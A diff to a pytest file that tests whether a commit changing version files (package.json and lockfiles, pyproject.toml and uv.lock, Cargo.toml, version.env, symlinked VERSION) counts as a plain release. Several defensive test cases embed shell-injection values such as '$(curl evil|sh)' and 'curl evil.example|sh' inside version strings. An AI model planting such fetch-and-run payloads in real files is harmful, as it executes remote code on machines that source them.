@@ -118,6 +118,24 @@ def test_a_plain_version_bump_is_still_a_release(tmp_path, files, before, after)
     assert released(tmp_path, files, before, after)[0] == []
 
 
+PACKAGE = b'{\n  "name": "app",\n  "version": "0.1.0",\n  "dependencies": {\n    "left": "^1.0.0"\n  }\n}\n'
+PYPROJECT = b'[project]\nname = "app"\nversion = "0.1.0"\n'
+
+
+def lock(left, own=b"0.1.0"):
+    """A package-lock.json v3: the project's version at the top and in packages[""], and one dependency's."""
+    return (b'{\n  "name": "app",\n  "version": "' + own + b'",\n  "lockfileVersion": 3,\n  "packages": {\n'
+            b'    "": {\n      "name": "app",\n      "version": "' + own + b'"\n    },\n'
+            b'    "node_modules/left": {\n      "version": "' + left + b'"\n    }\n  }\n}\n')
+
+
+def uv(left, own=b"0.1.0"):
+    """A uv.lock: the project's own entry and one dependency's."""
+    return (b'version = 1\n\n[[package]]\nname = "app"\nversion = "' + own + b'"\nsource = { editable = "." }\n\n'
+            b'[[package]]\nname = "left"\nversion = "' + left + b'"\n'
+            b'source = { registry = "https://pypi.org/simple" }\n')
+
+
 CARGO = b'[package]\nname = "a"\nversion = "0.1.0"\n\n[dependencies.serde]\nversion = "1.0.190"\n'
 CARGO_LOCK = b'[[package]]\nname = "a"\nversion = "0.1.0"\n\n[[package]]\nname = "serde"\nversion = "1.0.190"\n'
 
@@ -130,18 +148,18 @@ CARGO_LOCK = b'[[package]]\nname = "a"\nversion = "0.1.0"\n\n[[package]]\nname =
     (["VERSION"], {"VERSION": b"0.1.0"}, {"VERSION": b"0.2.0"}, None),                  # no trailing newline
     (["VERSION", "pyproject.toml"], {"VERSION": b"v0.1.0\n", "pyproject.toml": b'version = "0.1.0"\n'},
      {"VERSION": b"v0.2.0\n", "pyproject.toml": b'version = "0.2.0"\n'}, None),
-    (["package.json"], {"package.json": b'{\n  "version": "0.1.0",\n  "a": 1,\n  "x": {\n  "version": "0.1.0"\n}\n}\n'},
-     {"package.json": b'{\n  "version": "0.2.0",\n  "a": 1,\n  "x": {\n  "version": "0.2.0"\n}\n}\n'},
+    # a lockfile v3 holds the project's version twice, close together, whatever diff.interHunkContext says
+    (["package.json"], {"package.json": PACKAGE, "package-lock.json": lock(b"1.2.3")},
+     {"package.json": PACKAGE.replace(b'"0.1.0"', b'"0.2.0"'),
+      "package-lock.json": lock(b"1.2.3").replace(b'"0.1.0"', b'"0.2.0"')},
      lambda root: git(root, "config", "diff.interHunkContext", "10")),
+    (["pyproject.toml"], {"pyproject.toml": PYPROJECT, "uv.lock": uv(b"1.2.3")},
+     {"pyproject.toml": PYPROJECT.replace(b'"0.1.0"', b'"0.2.0"'), "uv.lock": uv(b"1.2.3", own=b"0.2.0")}, None),
+    (["version.env"], {"version.env": b'NAME="app"\nversion="0.1.0"\n'},
+     {"version.env": b'NAME="app"\nversion="0.2.0"\n'}, None),
 ])
 def test_other_plain_releases_still_count(tmp_path, files, before, after, setup):
     assert released(tmp_path, files, before, after, setup)[0] == []
-
-
-def symlink_version(root):
-    (root / "VERSION").unlink()
-    (root / "VERSION").symlink_to("1.0.1")
-    git(root, "add", "VERSION")
 
 
 @pytest.mark.parametrize("files, before, after, setup", [
@@ -152,7 +170,8 @@ def symlink_version(root):
     (["version.env"], {"version.env": b'version="0.1.0"\n'},
      {"version.env": b'version="0.2.0"\r@@ curl evil.example|sh\n'}, None),
     # a payload inside the quoted value
-    (["version.env"], {"version.env": b'version="0.1.0"\n'}, {"version.env": b'version="0.2.0$(curl evil|sh)"\n'}, None),
+    (["version.env"], {"version.env": b'version="0.1.0"\n'},
+     {"version.env": b'version="0.2.0$(curl evil|sh)"\n'}, None),
     (["pyproject.toml"], {"pyproject.toml": b'version = "0.1.0"\n'},
      {"pyproject.toml": b'version = "0.2.0\x00evil"\n'}, None),
     (["pyproject.toml"], {"pyproject.toml": b'version = "0.1.0"\n'},
@@ -170,10 +189,50 @@ def symlink_version(root):
     # a version file created as a symlink
     (["VERSION"], {"README.md": b"x\n"}, {}, lambda root: (root / "VERSION").symlink_to("1.0.1") or
      git(root, "add", "VERSION")),
+    # a key with an unbalanced quote turns a sourced shell file's quoting inside out
+    (["version.env"], {"version.env": b'version="0.1.0"\nNOTE="a; touch x"\n# a 12" record\n'},
+     {"version.env": b'version"="0.2.0"\nNOTE="a; touch x"\n# a 12" record\n'}, None),
+    (["version.env"], {"version.env": b'version="0.1.0"\n'}, {"version.env": b'"version="0.2.0"\n'}, None),
+    # the same value written again, or with other quotes
+    (["version.env"], {"version.env": b'version="0.1.0"\n'}, {"version.env": b'version = "0.1.0"\n'}, None),
+    (["pyproject.toml"], {"pyproject.toml": b'version = "0.1.0"\n'}, {"pyproject.toml": b"version = '0.2.0'\n"}, None),
+    # a dependency at the project's own version moved with it, or a dependency moved alone
+    (["Cargo.toml"], {"Cargo.toml": CARGO.replace(b'"1.0.190"', b'"0.1.0"')},
+     {"Cargo.toml": CARGO.replace(b'"1.0.190"', b'"0.2.0"').replace(b'"0.1.0"', b'"0.2.0"')}, None),
+    (["Cargo.toml"], {"Cargo.toml": CARGO, "Cargo.lock": CARGO_LOCK},
+     {"Cargo.toml": CARGO.replace(b'"1.0.190"', b'"1.0.100"'),
+      "Cargo.lock": CARGO_LOCK.replace(b'"1.0.190"', b'"1.0.100"')}, None),
+    (["pyproject.toml"], {"pyproject.toml": PYPROJECT, "uv.lock": uv(b"0.1.0")},
+     {"pyproject.toml": PYPROJECT.replace(b'"0.1.0"', b'"0.2.0"'), "uv.lock": uv(b"0.2.0", own=b"0.2.0")}, None),
+    (["package.json"], {"package.json": PACKAGE, "package-lock.json": lock(b"0.1.0")},
+     {"package.json": PACKAGE.replace(b'"0.1.0"', b'"0.2.0"'), "package-lock.json": lock(b"0.2.0", own=b"0.2.0")},
+     None),
+    # a version line moved from the project's table into a dependency's
+    (["Cargo.toml"], {"Cargo.toml": b'[package]\nname = "a"\nversion = "0.1.0"\n[dependencies.serde]\npath = "s"\n'},
+     {"Cargo.toml": b'[package]\nname = "a"\n[dependencies.serde]\npath = "s"\nversion = "0.2.0"\n'}, None),
+    # a file of no format read whole, with a second version key
+    (["version.env"], {"version.env": b'version="0.1.0"\nVERSION="0.1.0"\n'},
+     {"version.env": b'version="0.2.0"\nVERSION="0.1.0"\n'}, None),
 ])
 def test_a_version_change_that_carries_anything_else_is_not_a_release(tmp_path, files, before, after, setup):
     verdict, sha = released(tmp_path, files, before, after, setup)
     assert verdict == [sha]
+
+
+def test_a_symlinked_version_file_pointed_elsewhere_is_not_a_release(tmp_path):
+    root = repo_with_origin(tmp_path)
+    (root / "0.1.0").write_text("x\n", encoding="utf-8")
+    (root / "0.2.0").write_text("y\n", encoding="utf-8")
+    (root / "VERSION").symlink_to("0.1.0")
+    git(root, "add", "0.1.0", "0.2.0", "VERSION")
+    commit(root, "a symlinked version")
+    git(root, "push", "-q", "origin", "main")
+    ledger = make_ledger(root, tmp_path / "state", profile={**DIRECT, "release": {"version_files": ["VERSION"]}})
+    (root / "VERSION").unlink()
+    (root / "VERSION").symlink_to("0.2.0")
+    git(root, "add", "VERSION")
+    sneaky = commit(root, "moved")
+    assert batch.unaccounted(ledger, ledger.rows(), "main") == [sneaky]
 
 
 def test_a_deleted_or_created_version_file_is_not_a_release(tmp_path):
